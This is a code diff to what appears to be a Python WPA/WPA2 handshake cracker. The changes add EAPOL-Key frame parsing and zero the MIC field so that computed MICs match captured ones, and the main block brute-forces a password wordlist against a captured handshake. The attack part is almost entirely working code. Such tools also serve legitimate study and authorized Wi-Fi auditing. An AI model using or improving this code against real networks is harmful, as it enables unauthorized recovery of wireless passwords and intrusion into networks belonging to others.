@@ -1,6 +1,8 @@
 
 import hashlib
 import hmac
+import struct
+
 path = "networks\\attacks\\Aircrack-ng\\passwords.txt"
 
 
@@ -18,6 +20,43 @@ class WiFiVerifier:
             i += 1
         return R[:blen]
 
+    def _prepare_eapol_frame(self, eapol_frame: bytes) -> tuple[bytes, int]:
+        """
+        Validates the EAPOL-Key structure, trims trailing bytes, extracts the key
+        descriptor version, and zeroes out the MIC field.
+        """
+        if len(eapol_frame) < 99:
+            raise ValueError("EAPOL frame is too short to be a valid EAPOL-Key message")
+
+        _version, packet_type, body_len = struct.unpack("!BBH", eapol_frame[:4])
+        if packet_type != 3:  # 3 == EAPOL-Key
+            raise ValueError(f"Expected EAPOL-Key (type 3), got type {packet_type}")
+
+        total_eapol_len = 4 + body_len
+        if len(eapol_frame) < total_eapol_len:
+            raise ValueError("Truncated EAPOL frame")
+        eapol_frame = eapol_frame[:total_eapol_len]
+
+        key_info = int.from_bytes(eapol_frame[5:7], byteorder="big")
+        key_version = key_info & 0x0007
+
+        mic_offset = 81
+        mic_len = 16
+
+        key_data_len_offset = mic_offset + mic_len
+        key_data_len = int.from_bytes(
+            eapol_frame[key_data_len_offset : key_data_len_offset + 2], byteorder="big"
+        )
+        if key_data_len_offset + 2 + key_data_len != total_eapol_len:
+            raise ValueError("EAPOL Key Data length mismatch with frame structure")
+
+        zeroed_eapol = (
+            eapol_frame[:mic_offset]
+            + (b"\x00" * mic_len)
+            + eapol_frame[mic_offset + mic_len :]
+        )
+        return zeroed_eapol, key_version
+
     def check_pass(self, password: str, cyper_msg: dict, arg=None) -> bool:
         """
         Verifies a password against handshake data by automatically detecting the protocol version
@@ -30,11 +69,10 @@ class WiFiVerifier:
         anonce = bytes.fromhex(cyper_msg["anonce"])
         snonce = bytes.fromhex(cyper_msg["snonce"])
         target_mic = bytes.fromhex(cyper_msg["mic"])
-        eapol_frame = bytes.fromhex(cyper_msg["eapol_frame"])
+        raw_eapol_frame = bytes.fromhex(cyper_msg["eapol_frame"])
 
-        # 2. Auto-detect protocol version from the Key Information field (bytes 5-7)
-        key_info = int.from_bytes(eapol_frame[5:7], byteorder="big")
-        key_version = key_info & 0x0007  # Extract the lower 3 bits (Key Descriptor Version)
+        # 2. Validate EAPOL structure, zero out the MIC, and detect protocol version
+        zeroed_eapol, key_version = self._prepare_eapol_frame(raw_eapol_frame)
 
         # 3. Calculate the PMK (identical in WPA and WPA2)
         pmk = hashlib.pbkdf2_hmac(
@@ -42,7 +80,7 @@ class WiFiVerifier:
             password=password.encode("utf-8"),
             salt=ssid,
             iterations=4096,
-            dklen=32
+            dklen=32,
         )
 
         # 4. Sort MAC addresses and nonces, and derive the PTK
@@ -53,13 +91,13 @@ class WiFiVerifier:
         ptk = self._custom_prf512(pmk, b"Pairwise key expansion", data)
         kck = ptk[:16]  # The first 16 bytes are the Key Confirmation Key (KCK)
 
-        # 5. Select the signature algorithm based on the version auto-detected from the packet
+        # 5. Calculate the MIC over the zeroed EAPOL frame
         if key_version == 1:
             # Version 1 = WPA (TKIP) -> HMAC-MD5 signature
-            calculated_mic = hmac.new(kck, eapol_frame, hashlib.md5).digest()
+            calculated_mic = hmac.new(kck, zeroed_eapol, hashlib.md5).digest()
         elif key_version == 2:
             # Version 2 = WPA2 (CCMP/AES) -> HMAC-SHA1 signature (truncated to 16 bytes)
-            calculated_mic = hmac.new(kck, eapol_frame, hashlib.sha1).digest()[:16]
+            calculated_mic = hmac.new(kck, zeroed_eapol, hashlib.sha1).digest()[:16]
         else:
             raise ValueError(f"Unsupported Key Descriptor Version: {key_version}")
 
@@ -187,7 +225,7 @@ if __name__ == "__main__":
     print(msg["ssid"])    
     print("Direct check ('12345678'):", verifier.check_pass("12345678", msg))
     print("Direct check ('passw'):", verifier.check_pass("passw", msg))
-    found = gen_pass(msg, path, verifier.check_pass, start_index=3100000)
+    found = gen_pass(msg, path, verifier.check_pass, start_index=5500000)
     print("Found password from list:", found)
 
 
